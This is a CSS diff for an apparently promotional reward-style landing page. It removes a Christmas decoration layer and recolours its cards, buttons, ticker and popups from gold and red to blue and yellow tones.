@@ -41,32 +41,6 @@
             background-attachment: fixed;
         }
 
-        /* ============================================================
-           CHRISTMAS DECOR LAYER — string lights, candy, baubles
-           ============================================================ */
-        body::before {
-            content: '';
-            position: fixed; inset: 0; z-index: 0; pointer-events: none;
-            background-image:
-                /* warm string lights across top */
-                radial-gradient(circle at 5%  3%,  rgba(255,213,79,.95) 0 3px, transparent 4px),
-                radial-gradient(circle at 15% 6%,  rgba(255,213,79,.85) 0 3px, transparent 4px),
-                radial-gradient(circle at 25% 2%,  rgba(255,213,79,.95) 0 3px, transparent 4px),
-                radial-gradient(circle at 35% 7%,  rgba(255,213,79,.85) 0 3px, transparent 4px),
-                radial-gradient(circle at 45% 3%,  rgba(255,213,79,.95) 0 3px, transparent 4px),
-                radial-gradient(circle at 55% 6%,  rgba(255,213,79,.85) 0 3px, transparent 4px),
-                radial-gradient(circle at 65% 2%,  rgba(255,213,79,.95) 0 3px, transparent 4px),
-                radial-gradient(circle at 75% 7%,  rgba(255,213,79,.85) 0 3px, transparent 4px),
-                radial-gradient(circle at 85% 3%,  rgba(255,213,79,.95) 0 3px, transparent 4px),
-                radial-gradient(circle at 95% 6%,  rgba(255,213,79,.85) 0 3px, transparent 4px),
-                /* baubles at bottom */
-                radial-gradient(circle at 10% 92%, rgba(229,57,53,.8) 0 6px, transparent 7px),
-                radial-gradient(circle at 30% 96%, rgba(46,125,50,.8) 0 6px, transparent 7px),
-                radial-gradient(circle at 55% 93%, rgba(255,213,79,.8) 0 6px, transparent 7px),
-                radial-gradient(circle at 80% 97%, rgba(229,57,53,.8) 0 6px, transparent 7px);
-            opacity: .9;
-        }
-
         .btn-svg-icon { width: 20px; height: 20px; flex-shrink: 0; display: inline-block; vertical-align: middle; filter: drop-shadow(0 1px 2px rgba(0,0,0,0.3)); transition: transform 0.15s ease; }
         .btn-svg-icon.lg { width: 24px; height: 24px; }
         .btn-svg-icon.sm { width: 16px; height: 16px; }
@@ -98,39 +72,39 @@
         #intentBlock .intent-card {
             position: relative; z-index: 2; width: 100%; max-width: 400px;
             background: linear-gradient(180deg, rgba(255, 255, 255, 0.18) 0%, transparent 30%), linear-gradient(160deg, #4d6dff 0%, #1a3dff 45%, #0d1ecc 100%);
-            border: 3px solid #ffd54f; border-radius: 32px; padding: 34px 24px 30px; text-align: center;
-            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.55), 0 0 60px rgba(255, 213, 79, 0.55), inset 0 0 40px rgba(255, 255, 255, 0.08);
+            border: 3px solid #a7c4ff; border-radius: 32px; padding: 34px 24px 30px; text-align: center;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.55), 0 0 60px rgba(110, 168, 255, 0.55), inset 0 0 40px rgba(255, 255, 255, 0.08);
             overflow: hidden; animation: cardEnter 0.7s cubic-bezier(0.175, 0.885, 0.32, 1.275); margin: auto 0; flex-shrink: 0;
         }
-        #intentBlock .intent-badge { display: inline-flex; align-items: center; gap: 8px; padding: 6px 18px; background: linear-gradient(180deg, #ffe066 0%, #ffb300 100%); border: 2px solid #fff; border-radius: 30px; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; letter-spacing: 2.5px; color: #4a1f00; margin-bottom: 20px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 213, 79, 0.7); text-transform: uppercase; animation: badgeGlow 2.5s ease-in-out infinite; }
-        #intentBlock .intent-badge .badge-dot { width: 8px; height: 8px; border-radius: 50%; background: #e53935; box-shadow: 0 0 10px #e53935; animation: dotPulse 1.2s infinite; }
+        #intentBlock .intent-badge { display: inline-flex; align-items: center; gap: 8px; padding: 6px 18px; background: linear-gradient(180deg, #ffe066 0%, #ffb300 100%); border: 2px solid #fff; border-radius: 30px; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; letter-spacing: 2.5px; color: #4a1f00; margin-bottom: 20px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 215, 0, 0.7); text-transform: uppercase; animation: badgeGlow 2.5s ease-in-out infinite; }
+        #intentBlock .intent-badge .badge-dot { width: 8px; height: 8px; border-radius: 50%; background: #ff3b3b; box-shadow: 0 0 10px #ff3b3b; animation: dotPulse 1.2s infinite; }
         #intentBlock .intent-image-wrap { position: relative; width: 100%; max-width: 240px; margin: 0 auto 22px; display: flex; align-items: center; justify-content: center; }
-        #intentBlock .intent-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 20px; filter: drop-shadow(0 12px 28px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 28px rgba(255, 213, 79, 0.5)); animation: imgFloat 3s ease-in-out infinite; }
-        #intentBlock .intent-title { font-family: 'Fredoka', sans-serif; font-size: 26px; font-weight: 900; line-height: 1.15; letter-spacing: 1px; background: linear-gradient(180deg, #ffffff 0%, #ffd54f 40%, #ffb300 75%, #e53935 100%); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 20px rgba(255, 213, 79, 0.75)); margin-bottom: 12px; text-transform: uppercase; }
+        #intentBlock .intent-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 20px; filter: drop-shadow(0 12px 28px rgba(0, 0, 0, 0.55)) drop-shadow(0 0 28px rgba(255, 215, 0, 0.5)); animation: imgFloat 3s ease-in-out infinite; }
+        #intentBlock .intent-title { font-family: 'Fredoka', sans-serif; font-size: 26px; font-weight: 900; line-height: 1.15; letter-spacing: 1px; background: linear-gradient(180deg, #ffffff 0%, #ffe066 40%, #ffb300 75%, #ff8800 100%); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 20px rgba(255, 215, 0, 0.75)); margin-bottom: 12px; text-transform: uppercase; }
         #intentBlock .intent-subtitle { font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 500; line-height: 1.6; color: rgba(255, 255, 255, 0.92); margin-bottom: 8px; text-shadow: 0 2px 6px rgba(0, 0, 0, 0.4); }
-        #intentBlock .intent-subtitle strong { color: #ffd54f; font-weight: 800; text-shadow: 0 0 12px rgba(255, 213, 79, 0.75); }
+        #intentBlock .intent-subtitle strong { color: #ffe066; font-weight: 800; text-shadow: 0 0 12px rgba(255, 215, 0, 0.75); }
         #intentBlock .intent-danger-text { font-family: 'Poppins', sans-serif; font-size: 11.5px; font-weight: 700; color: #ff8888; margin-bottom: 20px; text-shadow: 0 0 10px rgba(255, 68, 68, 0.5); letter-spacing: 0.3px; }
         #intentBlock .intent-divider { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 0 auto 20px; width: 80%; }
-        #intentBlock .intent-divider .line { flex: 1; height: 2px; background: linear-gradient(90deg, transparent, rgba(255, 213, 79, 0.9), transparent); border-radius: 2px; }
-        #intentBlock .intent-divider .star { font-size: 12px; color: #ffd54f; filter: drop-shadow(0 0 8px rgba(255, 213, 79, 0.9)); }
-        #intentBlock .intent-steps { display: block; background: rgba(0, 0, 0, 0.38); border: 1.5px solid rgba(255, 213, 79, 0.7); border-radius: 16px; padding: 14px 18px; font-family: 'Poppins', sans-serif; font-size: 12px; line-height: 2; color: rgba(255, 255, 255, 0.92); text-align: left; box-shadow: 0 0 12px rgba(255, 213, 79, 0.35), inset 0 0 10px rgba(255, 213, 79, 0.1); margin-bottom: 26px; }
-        #intentBlock .intent-steps .steps-title { display: block; font-family: 'Orbitron', monospace; font-size: 11px; font-weight: 900; color: #ffd54f; letter-spacing: 1.8px; margin-bottom: 8px; text-transform: uppercase; text-shadow: 0 0 10px rgba(255, 213, 79, 0.5); }
-        #intentBlock .intent-steps strong { color: #ffd54f; font-weight: 800; }
-        #intentBlock .intent-steps .step-num { display: inline-flex; align-items: center; justify-content: center; width: 18px; height: 18px; border-radius: 50%; background: rgba(255, 213, 79, 0.2); border: 1.5px solid #ffd54f; color: #ffd54f; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; margin-right: 6px; vertical-align: middle; }
-        #intentBlock .auto-open-btn { position: relative; width: 100%; padding: 18px 24px; display: flex; align-items: center; justify-content: center; gap: 10px; background: linear-gradient(180deg, #fff9c4 0%, #ffd54f 25%, #ffb300 65%, #e53935 100%); border: 3px solid #ffffff; border-radius: 18px; font-family: 'Orbitron', monospace; font-size: 14px; font-weight: 900; letter-spacing: 2.5px; text-transform: uppercase; color: #4a1f00; cursor: pointer; overflow: hidden; box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 213, 79, 0.65); transition: transform 0.12s ease, box-shadow 0.12s ease; animation: btnPulse 2.4s ease-in-out infinite; margin-bottom: 20px; }
+        #intentBlock .intent-divider .line { flex: 1; height: 2px; background: linear-gradient(90deg, transparent, rgba(255, 215, 0, 0.9), transparent); border-radius: 2px; }
+        #intentBlock .intent-divider .star { font-size: 12px; color: #ffe066; filter: drop-shadow(0 0 8px rgba(255, 215, 0, 0.9)); }
+        #intentBlock .intent-steps { display: block; background: rgba(0, 0, 0, 0.38); border: 1.5px solid rgba(255, 215, 0, 0.7); border-radius: 16px; padding: 14px 18px; font-family: 'Poppins', sans-serif; font-size: 12px; line-height: 2; color: rgba(255, 255, 255, 0.92); text-align: left; box-shadow: 0 0 12px rgba(255, 215, 0, 0.35), inset 0 0 10px rgba(255, 215, 0, 0.1); margin-bottom: 26px; }
+        #intentBlock .intent-steps .steps-title { display: block; font-family: 'Orbitron', monospace; font-size: 11px; font-weight: 900; color: #ffe066; letter-spacing: 1.8px; margin-bottom: 8px; text-transform: uppercase; text-shadow: 0 0 10px rgba(255, 215, 0, 0.5); }
+        #intentBlock .intent-steps strong { color: #ffe066; font-weight: 800; }
+        #intentBlock .intent-steps .step-num { display: inline-flex; align-items: center; justify-content: center; width: 18px; height: 18px; border-radius: 50%; background: rgba(255, 215, 0, 0.2); border: 1.5px solid #ffe066; color: #ffe066; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; margin-right: 6px; vertical-align: middle; }
+        #intentBlock .auto-open-btn { position: relative; width: 100%; padding: 18px 24px; display: flex; align-items: center; justify-content: center; gap: 10px; background: linear-gradient(180deg, #fff9c4 0%, #ffe066 25%, #ffb300 65%, #ff8800 100%); border: 3px solid #ffffff; border-radius: 18px; font-family: 'Orbitron', monospace; font-size: 14px; font-weight: 900; letter-spacing: 2.5px; text-transform: uppercase; color: #4a1f00; cursor: pointer; overflow: hidden; box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 215, 0, 0.65); transition: transform 0.12s ease, box-shadow 0.12s ease; animation: btnPulse 2.4s ease-in-out infinite; margin-bottom: 20px; }
         #intentBlock .auto-open-btn:active { transform: translateY(6px); box-shadow: 0 0 0 #a66900, 0 4px 12px rgba(0, 0, 0, 0.5); }
         #intentBlock .auto-open-btn svg { width: 22px; height: 22px; flex-shrink: 0; animation: iconRocketFloat 1.6s ease-in-out infinite; }
         #intentBlock .intent-note { display: flex; align-items: center; justify-content: center; gap: 8px; font-family: 'Poppins', sans-serif; font-size: 10.5px; font-weight: 500; color: rgba(255, 255, 255, 0.75); letter-spacing: 0.5px; padding: 10px 14px; background: rgba(0, 0, 0, 0.25); border: 1px solid rgba(57, 255, 20, 0.3); border-radius: 12px; }
         #intentBlock .intent-note svg { width: 14px; height: 14px; color: #39ff14; filter: drop-shadow(0 0 8px rgba(57, 255, 20, 0.9)); flex-shrink: 0; }
 
         /* WINNERS TICKER */
-        .winners-ticker { position: fixed; top: 12px; left: 50%; transform: translateX(-50%); z-index: 500; display: flex; align-items: center; gap: 8px; padding: 8px 18px; background: linear-gradient(180deg, rgba(255, 255, 255, 0.15), rgba(0, 0, 0, 0.4)); border: 2px solid #ffd54f; border-radius: 30px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 213, 79, 0.6), inset 0 0 15px rgba(255, 213, 79, 0.15); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); max-width: calc(100% - 30px); animation: tickerGlow 3s ease-in-out infinite; }
-        @keyframes tickerGlow { 0%, 100% { box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 213, 79, 0.6), inset 0 0 15px rgba(255, 213, 79, 0.15); } 50% { box-shadow: 0 4px 0 #a66900, 0 0 45px rgba(255, 213, 79, 0.95), inset 0 0 20px rgba(255, 213, 79, 0.25); } }
+        .winners-ticker { position: fixed; top: 12px; left: 50%; transform: translateX(-50%); z-index: 500; display: flex; align-items: center; gap: 8px; padding: 8px 18px; background: linear-gradient(180deg, rgba(255, 255, 255, 0.15), rgba(0, 0, 0, 0.4)); border: 2px solid #ffe066; border-radius: 30px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 215, 0, 0.6), inset 0 0 15px rgba(255, 215, 0, 0.15); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); max-width: calc(100% - 30px); animation: tickerGlow 3s ease-in-out infinite; }
+        @keyframes tickerGlow { 0%, 100% { box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 215, 0, 0.6), inset 0 0 15px rgba(255, 215, 0, 0.15); } 50% { box-shadow: 0 4px 0 #a66900, 0 0 45px rgba(255, 215, 0, 0.95), inset 0 0 20px rgba(255, 215, 0, 0.25); } }
         .winners-ticker .ticker-live-dot { width: 8px; height: 8px; border-radius: 50%; background: #39ff14; box-shadow: 0 0 10px #39ff14; animation: livePulse 1.2s ease-in-out infinite; flex-shrink: 0; }
         @keyframes livePulse { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.4; transform: scale(0.75); } }
         .winners-ticker .ticker-text { font-family: 'Poppins', sans-serif; font-size: 11px; font-weight: 600; color: #fff; white-space: nowrap; display: flex; align-items: center; gap: 5px; transition: opacity 0.3s ease, transform 0.3s ease; }
-        .winners-ticker .ticker-text .ticker-gc-icon { width: 14px; height: 14px; vertical-align: middle; filter: drop-shadow(0 0 5px rgba(255, 213, 79, 0.8)); }
-        .winners-ticker .ticker-text .ticker-amount { color: #ffd54f; font-weight: 900; text-shadow: 0 0 10px rgba(255, 213, 79, 0.8); }
+        .winners-ticker .ticker-text .ticker-gc-icon { width: 14px; height: 14px; vertical-align: middle; filter: drop-shadow(0 0 5px rgba(255, 215, 0, 0.8)); }
+        .winners-ticker .ticker-text .ticker-amount { color: #ffe066; font-weight: 900; text-shadow: 0 0 10px rgba(255, 215, 0, 0.8); }
         .winners-ticker.fade-out .ticker-text { opacity: 0; transform: translateY(-6px); }
         .winners-ticker.fade-in .ticker-text { opacity: 1; transform: translateY(0); }
 
@@ -139,40 +113,40 @@
         @keyframes raysRotate { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
         .bg-glow { position: fixed; bottom: -20%; left: 50%; transform: translateX(-50%); width: 140%; height: 60%; background: radial-gradient(ellipse at center, rgba(110, 168, 255, 0.45) 0%, rgba(77, 109, 255, 0.25) 30%, transparent 70%); z-index: 0; pointer-events: none; filter: blur(30px); animation: glowPulse 4s ease-in-out infinite; }
         @keyframes glowPulse { 0%, 100% { opacity: 0.75; transform: translateX(-50%) scale(1); } 50% { opacity: 1; transform: translateX(-50%) scale(1.05); } }
-        .coin { position: fixed; z-index: 1; font-size: 26px; opacity: 0; pointer-events: none; filter: drop-shadow(0 0 10px rgba(255, 213, 79, 0.9)); animation: coinFloat linear infinite; }
+        .coin { position: fixed; z-index: 1; font-size: 26px; opacity: 0; pointer-events: none; filter: drop-shadow(0 0 10px rgba(255, 215, 0, 0.9)); animation: coinFloat linear infinite; }
         @keyframes coinFloat { 0% { transform: translateY(110vh) rotate(0deg); opacity: 0; } 10% { opacity: 1; } 90% { opacity: 1; } 100% { transform: translateY(-20vh) rotate(720deg); opacity: 0; } }
-        .sparkle { position: fixed; z-index: 1; width: 6px; height: 6px; border-radius: 50%; background: #fff; box-shadow: 0 0 10px #fff, 0 0 20px #ffd54f, 0 0 30px #e53935; pointer-events: none; animation: sparkleTwinkle 2.4s ease-in-out infinite; }
+        .sparkle { position: fixed; z-index: 1; width: 6px; height: 6px; border-radius: 50%; background: #fff; box-shadow: 0 0 10px #fff, 0 0 20px #6ea8ff, 0 0 30px #4d6dff; pointer-events: none; animation: sparkleTwinkle 2.4s ease-in-out infinite; }
         @keyframes sparkleTwinkle { 0%, 100% { opacity: 0; transform: scale(0.4); } 50% { opacity: 1; transform: scale(1.2); } }
         .confetti { position: fixed; top: -20px; width: 8px; height: 12px; z-index: 1; opacity: 0; pointer-events: none; animation: confettiFall 6s linear infinite; }
         @keyframes confettiFall { 0% { transform: translateY(-20px) rotate(0deg); opacity: 0; } 10% { opacity: 1; } 90% { opacity: 1; } 100% { transform: translateY(110vh) rotate(720deg); opacity: 0; } }
 
         /* MAIN APP */
         #missionApp { position: relative; z-index: 10; min-height: 100vh; min-height: 100dvh; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; padding: 70px 18px 40px; }
-        .mission-card { position: relative; width: 100%; max-width: 420px; background: linear-gradient(180deg, rgba(255, 255, 255, 0.18) 0%, transparent 30%), linear-gradient(160deg, #4d6dff 0%, #1a3dff 45%, #0d1ecc 100%); border: 3px solid #ffd54f; border-radius: 32px; padding: 36px 22px 28px; text-align: center; box-shadow: 0 25px 60px rgba(0, 0, 0, 0.55), 0 0 60px rgba(255, 213, 79, 0.55), inset 0 0 40px rgba(255, 255, 255, 0.08); overflow: hidden; animation: cardEnter 0.7s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
+        .mission-card { position: relative; width: 100%; max-width: 420px; background: linear-gradient(180deg, rgba(255, 255, 255, 0.18) 0%, transparent 30%), linear-gradient(160deg, #4d6dff 0%, #1a3dff 45%, #0d1ecc 100%); border: 3px solid #a7c4ff; border-radius: 32px; padding: 36px 22px 28px; text-align: center; box-shadow: 0 25px 60px rgba(0, 0, 0, 0.55), 0 0 60px rgba(110, 168, 255, 0.55), inset 0 0 40px rgba(255, 255, 255, 0.08); overflow: hidden; animation: cardEnter 0.7s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
         @keyframes cardEnter { 0% { transform: scale(0.85) translateY(30px); opacity: 0; } 100% { transform: scale(1) translateY(0); opacity: 1; } }
         .mission-card::before { content: ''; position: absolute; top: 0; left: -100%; width: 60%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.35), transparent); transform: skewX(-20deg); animation: cardShine 4s ease-in-out infinite; pointer-events: none; }
         @keyframes cardShine { 0% { left: -100%; } 40% { left: 150%; } 100% { left: 150%; } }
-        .mission-badge { display: inline-flex; align-items: center; gap: 8px; padding: 6px 18px; background: linear-gradient(180deg, #ffe066 0%, #ffb300 100%); border: 2px solid #fff; border-radius: 30px; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; letter-spacing: 2.5px; color: #4a1f00; margin-bottom: 18px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 213, 79, 0.7); text-transform: uppercase; animation: badgeGlow 2.5s ease-in-out infinite; }
-        @keyframes badgeGlow { 0%, 100% { box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 213, 79, 0.7); } 50% { box-shadow: 0 4px 0 #a66900, 0 0 45px rgba(255, 213, 79, 1); } }
-        .mission-badge .badge-dot { width: 8px; height: 8px; border-radius: 50%; background: #e53935; box-shadow: 0 0 10px #e53935; animation: dotPulse 1.2s infinite; }
+        .mission-badge { display: inline-flex; align-items: center; gap: 8px; padding: 6px 18px; background: linear-gradient(180deg, #ffe066 0%, #ffb300 100%); border: 2px solid #fff; border-radius: 30px; font-family: 'Orbitron', monospace; font-size: 10px; font-weight: 900; letter-spacing: 2.5px; color: #4a1f00; margin-bottom: 18px; box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 215, 0, 0.7); text-transform: uppercase; animation: badgeGlow 2.5s ease-in-out infinite; }
+        @keyframes badgeGlow { 0%, 100% { box-shadow: 0 4px 0 #a66900, 0 0 25px rgba(255, 215, 0, 0.7); } 50% { box-shadow: 0 4px 0 #a66900, 0 0 45px rgba(255, 215, 0, 1); } }
+        .mission-badge .badge-dot { width: 8px; height: 8px; border-radius: 50%; background: #ff3b3b; box-shadow: 0 0 10px #ff3b3b; animation: dotPulse 1.2s infinite; }
         @keyframes dotPulse { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.4; transform: scale(0.75); } }
         .mission-image-wrap { position: relative; width: 100%; max-width: 320px; margin: 0 auto 22px; display: flex; align-items: center; justify-content: center; }
-        .mission-image-wrap::before { content: ''; position: absolute; inset: -20px; background: radial-gradient(circle at center, rgba(255, 213, 79, 0.45) 0%, rgba(110, 168, 255, 0.25) 40%, transparent 70%); border-radius: 50%; filter: blur(18px); animation: imgGlow 3s ease-in-out infinite; z-index: 0; }
+        .mission-image-wrap::before { content: ''; position: absolute; inset: -20px; background: radial-gradient(circle at center, rgba(255, 215, 0, 0.45) 0%, rgba(110, 168, 255, 0.25) 40%, transparent 70%); border-radius: 50%; filter: blur(18px); animation: imgGlow 3s ease-in-out infinite; z-index: 0; }
         @keyframes imgGlow { 0%, 100% { opacity: 0.7; transform: scale(1); } 50% { opacity: 1; transform: scale(1.08); } }
-        .mission-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 22px; filter: drop-shadow(0 10px 25px rgba(0, 0, 0, 0.5)) drop-shadow(0 0 25px rgba(255, 213, 79, 0.5)); animation: imgFloat 3s ease-in-out infinite; }
+        .mission-image { position: relative; z-index: 1; width: 100%; max-width: 100%; height: auto; display: block; border-radius: 22px; filter: drop-shadow(0 10px 25px rgba(0, 0, 0, 0.5)) drop-shadow(0 0 25px rgba(255, 215, 0, 0.5)); animation: imgFloat 3s ease-in-out infinite; }
         @keyframes imgFloat { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-8px); } }
-        .mission-title { font-family: 'Fredoka', sans-serif; font-size: 28px; font-weight: 900; line-height: 1.15; letter-spacing: 1px; background: linear-gradient(180deg, #ffffff 0%, #ffd54f 40%, #ffb300 75%, #e53935 100%); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 20px rgba(255, 213, 79, 0.75)); margin-bottom: 10px; text-transform: uppercase; }
+        .mission-title { font-family: 'Fredoka', sans-serif; font-size: 28px; font-weight: 900; line-height: 1.15; letter-spacing: 1px; background: linear-gradient(180deg, #ffffff 0%, #ffe066 40%, #ffb300 75%, #ff8800 100%); -webkit-background-clip: text; background-clip: text; color: transparent; filter: drop-shadow(0 0 20px rgba(255, 215, 0, 0.75)); margin-bottom: 10px; text-transform: uppercase; }
         .mission-subtitle { font-family: 'Poppins', sans-serif; font-size: 13px; font-weight: 500; line-height: 1.6; color: rgba(255, 255, 255, 0.92); margin-bottom: 22px; text-shadow: 0 2px 6px rgba(0, 0, 0, 0.4); }
-        .mission-subtitle strong { color: #ffd54f; font-weight: 800; text-shadow: 0 0 12px rgba(255, 213, 79, 0.75); }
+        .mission-subtitle strong { color: #ffe066; font-weight: 800; text-shadow: 0 0 12px rgba(255, 215, 0, 0.75); }
         .mission-divider { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 18px auto; width: 80%; }
-        .mission-divider .line { flex: 1; height: 2px; background: linear-gradient(90deg, transparent, rgba(255, 213, 79, 0.9), transparent); border-radius: 2px; }
-        .mission-divider .star { font-size: 12px; color: #ffd54f; filter: drop-shadow(0 0 8px rgba(255, 213, 79, 0.9)); }
+        .mission-divider .line { flex: 1; height: 2px; background: linear-gradient(90deg, transparent, rgba(255, 215, 0, 0.9), transparent); border-radius: 2px; }
+        .mission-divider .star { font-size: 12px; color: #ffe066; filter: drop-shadow(0 0 8px rgba(255, 215, 0, 0.9)); }
         .mission-chips { display: flex; justify-content: center; gap: 6px; margin-bottom: 22px; flex-wrap: wrap; }
-        .mission-chip { display: flex; align-items: center; gap: 5px; padding: 7px 12px; background: rgba(0, 0, 0, 0.35); border: 1.5px solid rgba(255, 213, 79, 0.7); border-radius: 14px; font-family: 'Orbitron', monospace; font-size: 9px; font-weight: 800; color: #ffd54f; letter-spacing: 1.2px; text-transform: uppercase; box-shadow: 0 0 12px rgba(255, 213, 79, 0.35), inset 0 0 10px rgba(255, 213, 79, 0.1); }
+        .mission-chip { display: flex; align-items: center; gap: 5px; padding: 7px 12px; background: rgba(0, 0, 0, 0.35); border: 1.5px solid rgba(255, 215, 0, 0.7); border-radius: 14px; font-family: 'Orbitron', monospace; font-size: 9px; font-weight: 800; color: #ffe066; letter-spacing: 1.2px; text-transform: uppercase; box-shadow: 0 0 12px rgba(255, 215, 0, 0.35), inset 0 0 10px rgba(255, 215, 0, 0.1); }
         .mission-chip .chip-icon { font-size: 12px; }
 
-        .mission-btn { position: relative; width: 100%; padding: 18px 22px; display: flex; align-items: center; justify-content: center; gap: 12px; background: linear-gradient(180deg, #fff9c4 0%, #ffd54f 25%, #ffb300 65%, #e53935 100%); border: 3px solid #ffffff; border-radius: 18px; font-family: 'Orbitron', monospace; font-size: 15px; font-weight: 900; letter-spacing: 2.5px; text-transform: uppercase; color: #4a1f00; cursor: pointer; overflow: hidden; box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 213, 79, 0.65); transition: transform 0.12s ease, box-shadow 0.12s ease; animation: btnPulse 2.4s ease-in-out infinite; }
-        @keyframes btnPulse { 0%, 100% { box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 213, 79, 0.65); } 50% { box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 65px rgba(255, 213, 79, 1); } }
+        .mission-btn { position: relative; width: 100%; padding: 18px 22px; display: flex; align-items: center; justify-content: center; gap: 12px; background: linear-gradient(180deg, #fff9c4 0%, #ffe066 25%, #ffb300 65%, #ff8800 100%); border: 3px solid #ffffff; border-radius: 18px; font-family: 'Orbitron', monospace; font-size: 15px; font-weight: 900; letter-spacing: 2.5px; text-transform: uppercase; color: #4a1f00; cursor: pointer; overflow: hidden; box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 215, 0, 0.65); transition: transform 0.12s ease, box-shadow 0.12s ease; animation: btnPulse 2.4s ease-in-out infinite; }
+        @keyframes btnPulse { 0%, 100% { box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 40px rgba(255, 215, 0, 0.65); } 50% { box-shadow: 0 6px 0 #a66900, 0 10px 25px rgba(0, 0, 0, 0.55), 0 0 65px rgba(255, 215, 0, 1); } }
         .mission-btn::before { content: ''; position: absolute; top: 0; left: -100%; width: 60%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.7), transparent); transform: skewX(-20deg); animation: btnShine 2.5s ease-in-out infinite; }
         @keyframes btnShine { 0% { left: -100%; } 60% { left: 150%; } 100% { left: 150%; } }
         .mission-btn:active { transform: translateY(6px); box-shadow: 0 0 0 #a66900, 0 4px 12px rgba(0, 0, 0, 0.5); }
@@ -183,73 +157,54 @@
         .mission-note svg { width: 12px; height: 12px; color: #39ff14; filter: drop-shadow(0 0 8px rgba(57, 255, 20, 0.8)); flex-shrink: 0; }
 
         /* POPUPS */
-        .popup-overlay { display: none; position: fixed; inset: 0; z-index: 99999; background: rgba(2, 6, 58, 0.93); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); align-items: center; justify-content: center; padding: 20px; animation: popupFadeIn 0.3s ease; overflow-y: auto; }
+        .popup-overlay { display: none; position: fixed; inset: 0; z-index: 99999; background: rgba(5, 10, 30, 0.92); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); align-items: center; justify-content: center; padding: 20px; animation: popupFadeIn 0.3s ease; overflow-y: auto; }
         .popup-overlay.show { display: flex; }
         @keyframes popupFadeIn { from { opacity: 0; } to { opacity: 1; } }
-        .popup-card { position: relative; width: 100%; max-width: 380px; background:
-            radial-gradient(circle at 15% 10%, rgba(255,213,79,.28) 0%, transparent 35%),
-            radial-gradient(circle at 90% 95%, rgba(229,57,53,.22) 0%, transparent 40%),
-            radial-gradient(circle at 85% 8%,  rgba(46,125,50,.22) 0%, transparent 35%),
-            linear-gradient(180deg, rgba(255,255,255,.20) 0%, transparent 30%),
-            linear-gradient(160deg, #4d6dff 0%, #1a3dff 45%, #0d1ecc 100%);
-            border: 3px solid #ffd54f; border-radius: 28px; padding: 30px 22px 24px; text-align: center; box-shadow: 0 25px 60px rgba(0, 0, 0, 0.7), 0 0 70px rgba(255, 213, 79, 0.55); animation: popupEnter 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); overflow: hidden; margin: auto; }
+        .popup-card { position: relative; width: 100%; max-width: 380px; background: linear-gradient(180deg, rgba(255, 255, 255, 0.18) 0%, transparent 30%), linear-gradient(160deg, #4d6dff 0%, #1a3dff 45%, #0d1ecc 100%); border: 3px solid #a7c4ff; border-radius: 28px; padding: 30px 22px 24px; text-align: center; box-shadow: 0 25px 60px rgba(0, 0, 0, 0.7), 0 0 60px rgba(110, 168, 255, 0.65); animation: popupEnter 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); overflow: hidden; margin: auto; }
         @keyframes popupEnter { 0% { transform: scale(0.7) translateY(30px); opacity: 0; } 100% { transform: scale(1) translateY(0); opacity: 1; } }
-        .popup-card::before { content: ''; position: absolute; inset: 0; pointer-events: none; z-index: 0;
-            background-image:
-                radial-gradient(circle at 8% 6%,  rgba(229,57,53,.85) 0 5px, transparent 6px),
-                radial-gradient(circle at 22% 4%, rgba(46,125,50,.85) 0 4px, transparent 5px),
-                radial-gradient(circle at 40% 3%, rgba(255,213,79,.95) 0 5px, transparent 6px),
